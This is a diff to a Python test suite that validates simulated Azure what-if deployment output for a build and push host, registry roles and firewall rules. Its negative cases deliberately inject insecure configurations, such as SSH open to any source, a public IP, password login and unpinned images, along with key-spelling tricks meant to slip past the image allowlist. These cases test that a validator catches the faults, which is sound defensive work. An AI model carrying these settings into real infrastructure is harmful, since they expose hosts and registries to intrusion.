+    for after in (a for afters in by_type.values() for a in afters):
+        if str(after.get("type", "")).casefold().startswith("microsoft.app/"):
+            refs = _aca_image_refs(after)
+        else:
+            refs = list(_image_ref_values(after))
+        for ref in refs:
+            _check_image_ref(ref, allowlist)
 
 
 # SIMULATED read-back values for the gateway environment (nothing is deployed yet).
@@ -5023,7 +6604,10 @@ def _synthetic_what_if(gateway_static_ip: str = "") -> dict:
               for role, pfx in REGISTRY_NAME_PREFIXES.items()}
     zone_id = prov + "Microsoft.Network/privateDnsZones/" + PRIVATE_DNS_ZONE
     ids = {n: prov + "Microsoft.ManagedIdentity/userAssignedIdentities/" + n for n in sorted(PULL_IDENTITY_NAMES)}
+    push_id = prov + "Microsoft.ManagedIdentity/userAssignedIdentities/" + PUSH_IDENTITY_NAME
+    nic_id = prov + f"Microsoft.Network/networkInterfaces/nic-{PUSH_HOST_VM}"
     subst = {"<infra>": prefixes[ACA_SUBNET_NAME], "<sandbox>": prefixes[SANDBOX_SUBNET_NAME],
+             "<build>": prefixes[BUILD_SUBNET_NAME],
              "<gateway>": f"{gateway_static_ip}/32" if gateway_static_ip else prefixes[ACA_SUBNET_NAME],
              "<registry-ip>": EXPECTED_ENDPOINT_IPS["registryEndpointIp"],
              "<data-ip>": EXPECTED_ENDPOINT_IPS["registryDataEndpointIp"],
@@ -5043,7 +6627,10 @@ def _synthetic_what_if(gateway_static_ip: str = "") -> dict:
         if name in FIREWALL_SUBNETS:
             return {"name": name, "properties": {"addressPrefix": prefixes[name]}}
         props = {"addressPrefix": prefixes[name], "networkSecurityGroup": {"id": nsg_ids[SUBNET_NSGS[name]]}}
-        if name == PE_SUBNET_NAME:
+        if name == BUILD_SUBNET_NAME:
+            props["routeTable"] = {"id": rt_ids[SUBNET_ROUTE_TABLES[name]]}
+            props["defaultOutboundAccess"] = False
+        elif name == PE_SUBNET_NAME:
             props["privateEndpointNetworkPolicies"] = "Enabled"
         else:
             props["delegations"] = [{"name": "Microsoft.App.environments",
@@ -5064,7 +6651,8 @@ def _synthetic_what_if(gateway_static_ip: str = "") -> dict:
 
     def rule_group(gname: str) -> dict:
         priority, colls = EXPECTED_FIREWALL_RULES[gname]
-        back = {"<infra>": prefixes[ACA_SUBNET_NAME], "<sandbox>": prefixes[SANDBOX_SUBNET_NAME]}
+        back = {"<infra>": prefixes[ACA_SUBNET_NAME], "<sandbox>": prefixes[SANDBOX_SUBNET_NAME],
+                "<build>": prefixes[BUILD_SUBNET_NAME]}
         return res("Microsoft.Network/firewallPolicies/ruleCollectionGroups", f"{policy_id}/ruleCollectionGroups/{gname}",
                    properties={"priority": priority, "ruleCollections": [
                        {"action": {"type": action}, "name": cname, "priority": cprio,
@@ -5195,6 +6783,29 @@ def _synthetic_what_if(gateway_static_ip: str = "") -> dict:
                           "roleDefinitionId": f"/subscriptions/{_FAKE_SUB}/providers/Microsoft.Authorization/"
                                               f"roleDefinitions/{ACR_PULL_ROLE_ID}"})
           for n, iid in enumerate(ids.values())],
+        # WI#27: AcrPush for the push identity on each registry, the push identity, the VM and its NIC.
+        *[res("Microsoft.Authorization/roleAssignments",
+              f"{acr_ids[role]}/providers/Microsoft.Authorization/roleAssignments/00000000-0000-0000-0001-00000000000{n}",
+              properties={"principalId": f"[reference('{push_id}', '2023-01-31').principalId]",
+                          "roleDefinitionId": f"/subscriptions/{_FAKE_SUB}/providers/Microsoft.Authorization/"
+                                              f"roleDefinitions/{ACR_PUSH_ROLE_ID}"})
+          for n, role in enumerate(REGISTRIES)],
+        res("Microsoft.ManagedIdentity/userAssignedIdentities", push_id, location=loc),
+        res("Microsoft.Network/networkInterfaces", nic_id, location=loc, properties={"ipConfigurations": [
+            {"name": "ipconfig", "properties": {"privateIPAllocationMethod": "Dynamic",
+                                                "subnet": {"id": f"{vnet_id}/subnets/{BUILD_SUBNET_NAME}"}}}]}),
+        res("Microsoft.Compute/virtualMachines", prov + f"Microsoft.Compute/virtualMachines/{PUSH_HOST_VM}", location=loc,
+            identity={"type": "UserAssigned", "userAssignedIdentities": {push_id: {}}}, properties={
+                "hardwareProfile": {"vmSize": PUSH_HOST_SIZE},
+                "networkProfile": {"networkInterfaces": [{"id": nic_id, "properties": {"deleteOption": "Delete"}}]},
+                # As in the live answer, which masks the SSH key's path and data and the customData.
+                "osProfile": {"adminUsername": PUSH_HOST_ADMIN, "allowExtensionOperations": True,
+                              "computerName": PUSH_HOST_VM, "customData": WHAT_IF_MASK, "linuxConfiguration": {
+                                  "disablePasswordAuthentication": True, "provisionVMAgent": True,
+                                  "ssh": {"publicKeys": [{"keyData": "*******", "path": "*******"}]}}},
+                "securityProfile": copy.deepcopy(PUSH_HOST_SECURITY),
+                "storageProfile": {"diskControllerType": "NVMe", "imageReference": dict(PUSH_HOST_IMAGE),
+                                   "osDisk": {"caching": "ReadWrite", "createOption": "FromImage", "deleteOption": "Delete"}}}),
         *[environment(name) for name in ENVIRONMENTS],
         *[diagnostics(target) for target in DIAG_TARGETS],
     ]
@@ -5440,7 +7051,7 @@ def _wi_pe_subnet_policies(r):
 
 def _wi_extra_subnet(r):
     _after_of(r, "Microsoft.Network/virtualNetworks")["properties"]["subnets"].append(
-        {"name": "snet-other", "properties": {"addressPrefix": "10.40.4.0/27"}})
+        {"name": "snet-other", "properties": {"addressPrefix": "10.40.5.0/27"}})
 
 
 def _wi_env_on_pe_subnet(r):
@@ -5774,6 +7385,130 @@ def _wi_firewall_diag_not_dedicated(r):
     _wi_diag_on(r, f"/azureFirewalls/{FIREWALL_NAME}/")["logAnalyticsDestinationType"] = None
 
 
+# ---- WI#27: the push host, AcrPush, build egress, image references
+
+
+def _wi_vm(r) -> dict:
+    return _after_of(r, "Microsoft.Compute/virtualMachines")
+
+
+def _wi_nic_ipconfig(r) -> dict:
+    return _after_of(r, "Microsoft.Network/networkInterfaces")["properties"]["ipConfigurations"][0]["properties"]
+
+
+def _wi_push_host_public_ip(r):
+    _wi_nic_ipconfig(r)["publicIPAddress"] = {"id": _rg_id(r) + "/providers/Microsoft.Network/publicIPAddresses/pip-push"}
+
+
+def _wi_push_host_in_sandbox_subnet(r):
+    ipc = _wi_nic_ipconfig(r)
+    ipc["subnet"]["id"] = ipc["subnet"]["id"].replace(BUILD_SUBNET_NAME, SANDBOX_SUBNET_NAME)
+
+
+def _wi_push_host_os(r) -> dict:
+    return _wi_vm(r)["properties"]["osProfile"]["linuxConfiguration"]
+
+
+def _wi_push_host_gets_gateway_identity(r):
+    gateway = next(c["after"]["id"] for c in r["changes"] if (c.get("after") or {}).get("name") == "id-lf-gateway")
+    _wi_vm(r)["identity"]["userAssignedIdentities"][gateway] = {}
+
+
+def _wi_push_identity_on_job(r):
+    push = next(c["after"]["id"] for c in r["changes"] if (c.get("after") or {}).get("name") == PUSH_IDENTITY_NAME)
+    _wi_job(r)["identity"] = {"type": "UserAssigned", "userAssignedIdentities": {push: {}}}
+
+
+def _wi_acrpush_for_gateway_identity(r):
+    gw = next(c["after"] for c in r["changes"] if (c.get("after") or {}).get("name") == "id-lf-gateway")
+    marks = {gw["id"].lower(), str((gw.get("properties") or {}).get("principalId", gw["id"])).lower()}
+    for c in r["changes"]:
+        a = c.get("after") or {}
+        if a.get("type") == "Microsoft.Authorization/roleAssignments" and any(
+                m in str(a["properties"]["principalId"]).lower() for m in marks):
+            a["properties"]["roleDefinitionId"] = a["properties"]["roleDefinitionId"].replace(ACR_PULL_ROLE_ID, ACR_PUSH_ROLE_ID)
+
+
+def _wi_acrpush_at_rg_scope(r):
+    sandbox = _wi_registry(r, "sandbox")["id"]
+    for c in r["changes"]:
+        a = c.get("after") or {}
+        if a.get("type") == "Microsoft.Authorization/roleAssignments" and a["id"].startswith(sandbox + "/"):
+            a["id"] = a["id"].replace(sandbox, _rg_id(r))
+            c["resourceId"] = a["id"]
+
+
+def _wi_build_subnet_delegated(r):
+    _wi_vnet_subnets(r)[BUILD_SUBNET_NAME]["properties"]["delegations"] = [
+        {"name": "Microsoft.App.environments", "properties": {"serviceName": "Microsoft.App/environments"}}]
+
+
+def _wi_build_nsg_ssh_inbound(r):
+    nsg = _after_named(r, "Microsoft.Network/networkSecurityGroups", BUILD_NSG)
+    nsg["properties"]["securityRules"].append({"name": "AllowSshInbound", "properties": {
+        "direction": "Inbound", "access": "Allow", "priority": 100, "protocol": "Tcp", "sourceAddressPrefix": "*",
+        "sourcePortRange": "*", "destinationAddressPrefix": EXPECTED_MAIN_PARAMS["buildSubnetPrefix"],
+        "destinationPortRange": "22"}})
+
+
+def _wi_firewall_build_docker_hub(r):
+    _wi_rcg(r, "rcg-build")["ruleCollections"][0]["rules"][0]["targetFqdns"].append("registry-1.docker.io")
+
+
+def _wi_build_subnet_default_outbound(r):
+    _wi_vnet_subnets(r)[BUILD_SUBNET_NAME]["properties"]["defaultOutboundAccess"] = True
+
+
+def _wi_push_host_cloud_init(text: str):
+    def mutate(r):
+        _wi_vm(r)["properties"]["osProfile"]["customData"] = base64.b64encode(text.encode()).decode()
+    return mutate
+
+
+def _wi_image_under_another_key(r):
+    _wi_job(r)["properties"]["template"]["containers"][0]["imageName"] = "mcr.microsoft.com/k8se/quickstart:latest"
+
+
+def _wi_image_uppercase_host_in_a_job(r):
+    _wi_job(r)["properties"]["template"]["containers"][0]["env"] = [
+        {"name": "BASE", "value": "MCR.microsoft.com/k8se/quickstart:latest"}]
+
+
+def _wi_expression_key_in_a_job(r):
+    _wi_job(r)["properties"]["template"]["containers"][0]["[format('{0}', 'image')]"] = "x"
+
+
+def _wi_job_template(r) -> dict:
+    return _wi_job(r)["properties"]["template"]
+
+
+# Fix round 3 (security M1/M2/M8, reviewer F1): the what-if image loop reads keys case-insensitively
+# and admits no expression in a Microsoft.App payload.
+def _wi_init_containers_cased_with_a_tag(r):
+    _wi_job_template(r)["InitContainers"] = [{"name": "init", "image": "mcr.microsoft.com/k8se/quickstart:latest"}]
+
+
+def _wi_init_containers_unresolved_reference(r):
+    _wi_job_template(r)["InitContainers"] = (
+        "[reference(resourceId('Microsoft.Resources/deployments', 'lf-poc-flow-log-storage'), '2025-04-01').outputs.init.value]")
+
+
+def _wi_duplicate_case_key(r):
+    _wi_job_template(r)["containers"][0]["Command"] = ["sh", "-c", "echo replaced"]
+
+
+def _wi_dotless_i_image_key(r):
+    _wi_job_template(r)["initContainers"] = [{"name": "init", "\u0131mage": "alpine:3"}]
+
+
+def _wi_registry_less_init_image(r):
+    _wi_job_template(r)["InitContainers"] = [{"name": "init", "image": "alpine:3"}]
+
+
+def _wi_image_by_tag_anywhere(r):
+    _after_of(r, "Microsoft.Storage/storageAccounts")["tags"] = {"image": "mcr.microsoft.com/k8se/quickstart:latest"}
+
+
 WHAT_IF_NEGATIVES = {
     "extra-create-public-ip": (_wi_extra_public_ip, r"what-if inventory drifted"),
     "delete": (_wi_delete, r"^Delete: "),
@@ -5831,7 +7566,7 @@ WHAT_IF_NEGATIVES = {
     "pe-subnet-policies-disabled": (_wi_pe_subnet_policies,
                                     r"private-endpoint subnet network policies drifted: [']Disabled[']"),
     "extra-subnet": (_wi_extra_subnet, r"subnets drifted: \['snet-aca-infra', 'snet-private-endpoints', 'snet-aca-sandbox', "
-                                        r"'AzureFirewallSubnet', 'AzureFirewallManagementSubnet', 'snet-other'\]"),
+                                        r"'AzureFirewallSubnet', 'AzureFirewallManagementSubnet', 'snet-build', 'snet-other'\]"),
     "env-on-private-endpoint-subnet": (_wi_env_on_pe_subnet,
                                        r"environment subnet is not the pinned subnet: cae-lf-agent-poc: .*snet-private-endpoints"),
     "law-local-auth-enabled": (_wi_law_local_auth, r"workspace local auth is not disabled"),
@@ -5901,7 +7636,7 @@ WHAT_IF_NEGATIVES = {
     "firewall-extra-application-rule": (_wi_fw_extra_rule, r"firewall rules drifted: rcg-platform: .*'sandbox-extra'"),
     "firewall-deny-all-removed": (lambda r: r.__setitem__("changes", [
         c for c in r["changes"] if not (c.get("after") or {}).get("id", "").endswith("/ruleCollectionGroups/rcg-deny-all")]),
-        r"what-if inventory drifted: .*'Microsoft.Network/firewallPolicies/ruleCollectionGroups': 1"),
+        r"what-if inventory drifted: .*'Microsoft.Network/firewallPolicies/ruleCollectionGroups': 2"),
     "firewall-deny-all-allows": (_wi_fw_deny_all_allows, r"firewall allow rule deny-all targets every FQDN"),
     "firewall-network-rule": (_wi_fw_network_rule, r"firewall rule sandbox-any is not an application rule: NetworkRule"),
     "firewall-on-sandbox-subnet": (_wi_fw_on_sandbox_subnet,
@@ -5956,6 +7691,49 @@ WHAT_IF_NEGATIVES = {
         "logAnalyticsDestinationType", None), r"diagnostic setting destination type drifted: dnspol-lf-agent-poc: None"),
     "firewall-diag-not-dedicated": (_wi_firewall_diag_not_dedicated,
                                     r"diagnostic setting destination type drifted: afw-lf-agent-poc: None"),
+    # ---- WI#27
+    "push-host-public-ip": (_wi_push_host_public_ip, r"push host NIC carries a public IP"),
+    "push-host-in-sandbox-subnet": (_wi_push_host_in_sandbox_subnet, r"push host NIC is not in snet-build"),
+    "push-host-password-login": (lambda r: _wi_push_host_os(r).__setitem__("disablePasswordAuthentication", False),
+                                 r"push host allows password login: False"),
+    "push-host-image-latest": (lambda r: _wi_vm(r)["properties"]["storageProfile"]["imageReference"].__setitem__(
+        "version", "latest"), r"push host OS image is not pinned by version: .latest."),
+    "push-host-no-encryption-at-host": (lambda r: _wi_vm(r)["properties"]["securityProfile"].__setitem__(
+        "encryptionAtHost", False), r"push host security profile drifted"),
+    "push-host-gets-gateway-identity": (_wi_push_host_gets_gateway_identity, r"push host identity drifted"),
+    "push-identity-on-the-probe-job": (_wi_push_identity_on_job, r"resource carries a managed identity block: .*jobs"),
+    "acrpush-for-the-gateway-identity": (_wi_acrpush_for_gateway_identity, r"role is not AcrPull: .*8311e382"),
+    "acrpush-at-resource-group-scope": (_wi_acrpush_at_rg_scope, r"AcrPush not scoped to a registry"),
+    "build-subnet-delegated": (_wi_build_subnet_delegated, r"push host subnet is delegated"),
+    "build-nsg-ssh-inbound": (_wi_build_nsg_ssh_inbound, r"nsg-lf-build Inbound rules drifted"),
+    "firewall-build-docker-hub": (_wi_firewall_build_docker_hub, r"firewall rules drifted: rcg-build: .*registry-1\.docker\.io"),
+    "image-by-tag-anywhere": (_wi_image_by_tag_anywhere,
+                              r"image reference is not pinned by digest: mcr\.microsoft\.com/k8se/quickstart:latest"),
+    # ---- WI#27 fix round 1
+    "build-subnet-default-outbound-access": (_wi_build_subnet_default_outbound,
+                                             r"push host subnet has default outbound access: True"),
+    "push-host-without-cloud-init": (lambda r: _wi_vm(r)["properties"]["osProfile"].pop("customData"),
+                                     r"push host has no cloud-init customData"),
+    "push-host-unmasked-other-cloud-init": (_wi_push_host_cloud_init("#cloud-config\nruncmd:\n  - [true]\n"),
+                                            r"push host cloud-init drifted: missing 'add -d 169\.254\.169\.254/32 -j DROP'"),
+    "image-under-another-key-in-a-job": (_wi_image_under_another_key,
+                                         r"image reference is not pinned by digest: mcr\.microsoft\.com/k8se/quickstart:latest"),
+    # ---- WI#27 fix round 2 (security N1, reviewer N6)
+    "image-uppercase-host-in-a-job": (_wi_image_uppercase_host_in_a_job,
+                                      r"image reference is not pinned by digest: MCR\.microsoft\.com/k8se/quickstart:latest"),
+    "expression-valued-key-in-a-job": (_wi_expression_key_in_a_job, r"expression-valued key in job-lf-egress-probe"),
+    # ---- WI#27 fix round 3 (allowlist by construction)
+    "init-containers-cased-with-a-tag": (_wi_init_containers_cased_with_a_tag,
+                                         r"image reference is not pinned by digest: mcr\.microsoft\.com/k8se/quickstart:latest"),
+    "init-containers-unresolved-reference": (_wi_init_containers_unresolved_reference,
+                                             r"unresolved expression in the what-if payload of job-lf-egress-probe at "
+                                             r"properties\.template\.initcontainers: \[reference\("),
+    "duplicate-case-key": (_wi_duplicate_case_key,
+                           r"duplicate key in job-lf-egress-probe at properties\.template\.containers\[\*\]: "
+                           r"'command' and 'Command' are equal after case-folding"),
+    "dotless-i-image-key": (_wi_dotless_i_image_key,
+                            r"non-ASCII key in job-lf-egress-probe at properties\.template\.initcontainers\[\*\]: '\u0131mage'"),
+    "registry-less-init-image": (_wi_registry_less_init_image, r"image reference is not pinned by digest: alpine:3"),
 }
 
 
@@ -6111,8 +7889,10 @@ def test_subscription_what_if_validates_without_creating_anything():
     argv = ["deployment", "sub", "what-if", "--subscription", SUBSCRIPTION, "--location", _const("location"),
             "--name", "lf-poc-whatif-test", "--template-file", str(MAIN),
             "--result-format", "FullResourcePayloads", "--no-pretty-print", "-o", "json"]
+    # WI#27: the push host's key is required; the placeholder is no key material (see its comment).
+    argv += ["--parameters", f"pushHostSshPublicKey={PLACEHOLDER_SSH_PUBLIC_KEY}"]
     if GATEWAY_STATIC_IP:
-        argv += ["--parameters", f"gatewayStaticIp={GATEWAY_STATIC_IP}"]
+        argv += [f"gatewayStaticIp={GATEWAY_STATIC_IP}"]
     assert argv[:3] == ["deployment", "sub", "what-if"]
     proc = _az(*argv, timeout=600)
     assert proc.returncode == 0, f"what-if failed:\n{proc.stderr.strip()[-2000:]}"
